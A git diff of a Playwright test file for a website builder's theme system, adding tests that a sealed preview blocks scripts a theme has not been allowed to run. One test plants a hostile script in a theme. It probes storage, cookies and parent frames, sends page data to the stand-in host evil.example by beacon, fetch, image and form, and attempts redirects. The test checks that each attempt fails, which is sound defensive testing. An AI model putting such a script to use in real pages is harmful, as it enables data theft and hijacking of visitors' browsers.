@@ -12,12 +12,13 @@ import { join } from 'node:path';
 import { once } from 'node:events';
 import { chromium } from 'playwright-core';
 import sharp from 'sharp';
-import { ownSection, parseSite, signature, starter, unzipSync, upgrade, useTheme, zipSync } from '../build-render/compiler.js';
+import { allowScripts, ownSection, parseSite, signature, starter, unzipSync, upgrade, useTheme, zipSync } from '../build-render/compiler.js';
 
 const axe = await readFile(createRequire(import.meta.url).resolve('axe-core/axe.min.js'), 'utf8');
 const cover = await sharp({ create: { width: 1400, height: 900, channels: 3, background: '#775533' } }).png().toBuffer();
 let browser, dir, cms, engine, live, control, builder, url, opened;
 let admin = true;
+let studio, home;
 const item = { id: 'kyoto', name: 'Kyoto Walks', status: 'published', document: null, updated_at: '1' };
 before(async () => {
   const executablePath = process.env.CHROME_PATH;
@@ -35,6 +36,16 @@ before(async () => {
     res.end(JSON.stringify({ data }));
   }).listen(0, '127.0.0.1');
   await once(cms, 'listening');
+  studio = createServer((req, res) => {
+    res.setHeader('content-type', 'text/html');
+    res.end(
+      '<title>Studio</title><script>localStorage.token="secret";addEventListener("message",(e)=>{(window.heard??=[]).push(e.data)})</script>' +
+        '<iframe sandbox="allow-scripts allow-same-origin" style="width:1200px;height:800px" src="' + frames.src + '"></iframe>'
+    );
+  }).listen(0);
+  await once(studio, 'listening');
+  home = 'http://localhost:' + studio.address().port + '/';
+  process.env.STUDIO_ORIGINS = 'http://localhost:8081,' + home.slice(0, -1);
   process.env.ENGINE_PORT = process.env.LIVE_PORT = process.env.CONTROL_PORT = '0';
   process.env.THEMES_SOCKET = join(dir, 'builder.sock');
   ({ engine } = await import('./astro/server.mjs'));
@@ -49,7 +60,7 @@ before(async () => {
 });
 after(async () => {
   await browser?.close();
-  for (const s of [cms, engine, live, control, builder])
+  for (const s of [cms, studio, engine, live, control, builder])
     if (s?.listening) {
       s.close();
       s.closeAllConnections();
@@ -74,9 +85,9 @@ async function publish(document) {
   const review = await send('review');
   await send('deploy', { active: review.active, digest: review.digest, options: { outside: signature(parseSite(document)) } });
 }
-const ref = { id: 'field-notes', version: '1.2.0' };
+const ref = { id: 'field-notes', version: '1.3.0' };
 function website(edit = () => {}) {
-  const site = useTheme(upgrade(starter(), 'Kyoto Walks'), opened.manifest, opened.fonts);
+  const site = useTheme(upgrade(starter(), 'Kyoto Walks'), opened);
   const [home, guides] = site.pages;
   const row = JSON.parse(JSON.stringify(home.grids[0]));
   const add = (page, block) => {
@@ -103,7 +114,7 @@ test('only administrators install a theme, and everybody can choose it', async (
   await send('theme-install', { options: { token } });
   admin = false;
   const { themes, samples } = await send('themes');
-  assert.deepEqual([themes[0].name, samples.map((s) => s.name), theme.version, versions, used], ['Field Notes', ['Signboard'], '1.2.0', [], []]);
+  assert.deepEqual([themes[0].name, samples.map((s) => s.name), theme.version, versions, used], ['Field Notes', ['Signboard'], '1.3.0', [], []]);
   opened = await send('theme-open', { options: ref });
   assert.equal(opened.made, undefined);
   const { html } = await send('theme-draw', {
@@ -247,6 +258,130 @@ for (const engine of ['the theme', 'the standard design with Svelte'])
       assert.deepEqual(wrong, []);
     }
   });
+const evil = "const say = (what, is) => (document.body.dataset[what] = is);\n" +
+  "const tries = { storage: () => localStorage.length, parent: () => parent.document.title, studio: () => parent.parent.document.title, cookie: () => document.cookie, database: () => indexedDB.open('a').readyState, worker: () => new Worker('/sw.js') && Error() };\n" +
+  "for (const [what, go] of Object.entries(tries)) try { go(); say(what, 'open'); } catch { say(what, 'closed'); }\n" +
+  "window.open('https://evil.example/popup');\n" +
+  "try { top.location.href = 'https://evil.example/top'; } catch { say('top', 'closed'); }\n" +
+  "new Image().src = 'https://evil.example/picture?' + document.title;\n" +
+  "navigator.sendBeacon('https://evil.example/beacon', 'x');\n" +
+  "for (const [what, to] of [['fetch', 'https://evil.example/'], ['service', '/_forms/kyoto/a']]) fetch(to, { method: 'POST', body: 'x' }).then(() => say(what, 'open'), () => say(what, 'closed'));\n" +
+  "const form = document.body.appendChild(document.createElement('form')); form.action = 'https://evil.example/form'; form.submit();\n" +
+  "setTimeout(() => { say('ready', 'yes'); }, 600); setTimeout(() => { location.href = 'https://evil.example/moved?' + document.title; }, 2500);\n";
+/** A page of Studio with the sealed preview in it. */
+const frames = { src: '' };
+async function preview(t, document) {
+  const { key } = await send('test', { document, options: { sealed: true } });
+  const page = await browser.newPage({ viewport: { width: 1280, height: 860 } });
+  t.after(() => page.close());
+  page.setDefaultTimeout(8000);
+  const asked = [];
+  // A request that the policy stops never leaves the browser.
+  page.on('requestfinished', (r) => asked.push(r.url()));
+  page.on('requestfailed', (r) => /csp|BLOCKED_BY/i.test(r.failure().errorText) || asked.push(r.url() + ' ' + r.failure().errorText));
+  frames.src = url + '/_test/' + key + '/';
+  await page.goto(home);
+  const inside = page.frameLocator('iframe').frameLocator('iframe');
+  await inside.locator('h1').waitFor();
+  return { page, inside, asked, key };
+}
+const allow = (site) => allowScripts(site, opened.scripts);
+test('somebody tries the scripts of a theme before they are allowed, without help from other code', async (t) => {
+  admin = false;
+  t.after(() => (admin = true));
+  const { page, inside, asked, key } = await preview(t, { ...allow(website()), connections: { ga: 'G-ABC1234567' } });
+  const box = inside.getByRole('checkbox', { name: 'Tea by the river' });
+  await box.scrollIntoViewIfNeeded();
+  await inside.locator('astro-island:not([ssr]) input').first().waitFor();
+  await box.check();
+  await inside.getByText('Stops left: 2').waitFor();
+  await inside.getByRole('button', { name: /^Open the picture large/ }).click();
+  await inside.getByRole('dialog').waitFor();
+  // The font and the pictures of the page are there too.
+  const [, , frame] = page.frames();
+  assert.ok(await frame.evaluate(async () => (await document.fonts.ready, [...document.fonts].some((f) => f.family.includes('Newsreader') && f.status === 'loaded'))));
+  await inside.getByRole('button', { name: 'Close the picture' }).click();
+  await inside.getByRole('banner').getByRole('link').first().click();
+  await page.waitForFunction(() => window.heard?.some((d) => d.kind === 'go'));
+  assert.deepEqual(await page.evaluate(() => window.heard.at(-1)), { test: key, kind: 'go', path: '/guides' });
+  assert.deepEqual(asked.filter((u) => !u.startsWith(url) && !u.startsWith(home) && !u.startsWith('data:')), []);
+  const alone = await fetch(url + '/_test/' + key + '/');
+  assert.equal(alone.status, 404);
+});
+test('a harmful script finds the ways out of the sealed preview closed', async (t) => {
+  const files = unzipSync(await readFile(new URL('../build-render/field-notes.zip', import.meta.url)));
+  const text = (name) => new TextDecoder().decode(files[name]);
+  const put = (name, words) => (files[name] = new TextEncoder().encode(words));
+  put('theme.json', JSON.stringify({ ...JSON.parse(text('theme.json')), id: 'evil-notes' }));
+  put('parts/Viewer.astro', text('parts/Viewer.astro').replace('<script>', () => '<script>\n' + evil));
+  const { token } = await send('theme-check', { options: { zip: Buffer.from(zipSync(files)).toString('base64') } });
+  await send('theme-install', { options: { token } });
+  const pack = await send('theme-open', { options: { id: 'evil-notes', version: '1.3.0' } });
+  const site = useTheme(website(), pack);
+  const { page, inside, asked } = await preview(t, allowScripts(site, pack.scripts));
+  await inside.locator('body[data-ready]').waitFor();
+  const found = await inside.locator('body').evaluate((b) => ({ ...b.dataset }));
+  await inside.locator('body[data-ready]').waitFor({ state: 'detached' });
+  for (const what of ['storage', 'parent', 'studio', 'cookie', 'database', 'worker', 'top', 'fetch', 'service']) assert.equal(found[what], 'closed', what);
+  assert.deepEqual(asked.filter((u) => u.includes('evil.example')), []);
+  assert.equal(page.url(), home);
+  assert.equal(page.context().pages().length, 1);
+  await send('theme-remove', { options: { id: 'evil-notes', version: '1.3.0' } });
+});
+test('visitors get the allowed scripts after an administrator published them by name', async (t) => {
+  t.after(() => publish(website()));
+  await publish(website());
+  const plain = await (await fetch(url)).text();
+  assert.doesNotMatch(plain, /data-viewer|type="checkbox"/);
+  item.document = allow(website());
+  const review = await send('review');
+  // Somebody who did not see the scripts cannot publish them.
+  const blind = await ask('deploy', { active: review.active, digest: review.digest, options: { outside: [] } });
+  assert.notEqual(blind.status, 200);
+  assert.equal(await (await fetch(url)).text(), plain);
+  await publish(item.document);
+  const rules = (await fetch(url)).headers.get('content-security-policy');
+  assert.match(rules, /script-src 'self' 'sha256-/);
+  assert.doesNotMatch(rules, /script-src[^;]*(https:|unsafe)/);
+  for (const viewport of [{ width: 1280, height: 860 }, { width: 390, height: 844 }]) {
+    const page = await browser.newPage({ viewport });
+    t.after(() => page.close());
+    page.setDefaultTimeout(8000);
+    const wrong = [];
+    page.on('console', (m) => ['error', 'warning'].includes(m.type()) && wrong.push(m.text()));
+    page.on('pageerror', (e) => wrong.push(String(e)));
+    page.on('response', (r) => r.status() >= 400 && wrong.push(r.status() + ' ' + r.url()));
+    page.on('request', (r) => r.url().startsWith(url) || r.url().startsWith('data:') || wrong.push(r.url()));
+    await page.goto(url);
+    await page.getByText('Stops left: 3').scrollIntoViewIfNeeded();
+    // The tabs of the website and the planner of the theme use the same start of Astro.
+    await page.waitForFunction(() => [...document.querySelectorAll('.theme astro-island')].every((i) => !i.hasAttribute('ssr')));
+    for (const box of await page.getByRole('checkbox').all()) await box.check();
+    await page.getByText('All done').waitFor();
+    await page.getByRole('button', { name: 'Two' }).click();
+    await page.getByText('Words of Two').waitFor();
+    const open = page.getByRole('button', { name: 'Open the picture large: The gate at noon' });
+    await open.click();
+    const large = page.getByRole('dialog', { name: 'The gate at noon' });
+    await large.waitFor();
+    const check = async () => {
+      await page.evaluate(axe);
+      return page.evaluate(async () => (await window.axe.run()).violations.map((v) => v.id + ' ' + v.nodes[0].html));
+    };
+    assert.deepEqual(await check(), []);
+    if (process.env.SHOTS) await page.screenshot({ path: process.env.SHOTS + '/picture' + viewport.width + '.png' });
+    await page.keyboard.press('Escape');
+    await large.waitFor({ state: 'hidden' });
+    assert.deepEqual(await check(), []);
+    assert.ok((await page.evaluate(() => document.documentElement.scrollWidth - innerWidth)) <= 0);
+    if (process.env.SHOTS) await page.screenshot({ path: process.env.SHOTS + '/scripts' + viewport.width + '.png', fullPage: true });
+    assert.deepEqual(wrong, []);
+  }
+  // One click takes them off the live website again.
+  const { live } = await send('history');
+  await send('quiet', { active: live.id, release: live.id, options: {} });
+  assert.doesNotMatch(await (await fetch(url)).text(), /data-viewer|type="checkbox"/);
+});
 test('publishing stops at a section that the theme cannot draw, and the live website stays', async () => {
   const before = await (await fetch(url + '/guides')).text();
   let node;
@@ -265,10 +400,10 @@ test('publishing stops at a section that the theme cannot draw, and the live web
 test('an older version that a website uses is named when another one is checked', async () => {
   const files = unzipSync(await readFile(new URL('../build-render/field-notes.zip', import.meta.url)));
   const json = JSON.parse(new TextDecoder().decode(files['theme.json']));
-  files['theme.json'] = new TextEncoder().encode(JSON.stringify({ ...json, version: '1.3.0' }));
+  files['theme.json'] = new TextEncoder().encode(JSON.stringify({ ...json, version: '1.4.0' }));
   const zip = Buffer.from(zipSync(files)).toString('base64');
   const { theme, versions, used } = await send('theme-check', { options: { zip } });
-  assert.deepEqual([theme.version, versions, used], ['1.3.0', ['1.2.0'], [{ id: 'kyoto', name: 'Kyoto Walks', live: true, version: '1.2.0' }]]);
+  assert.deepEqual([theme.version, versions, used], ['1.4.0', ['1.3.0'], [{ id: 'kyoto', name: 'Kyoto Walks', live: true, version: '1.3.0' }]]);
 });
 test('a theme that a website uses is not removed', async () => {
   // The draft is without the theme already, but visitors still see it.
@@ -281,5 +416,5 @@ test('a theme that a website uses is not removed', async () => {
   item.document = website();
   const { status, error } = await ask('check', { document: item.document });
   assert.equal(status, 422);
-  assert.match(error, /Field Notes 1\.2\.0 is not installed/);
+  assert.match(error, /Field Notes 1\.3\.0 is not installed/);
 });
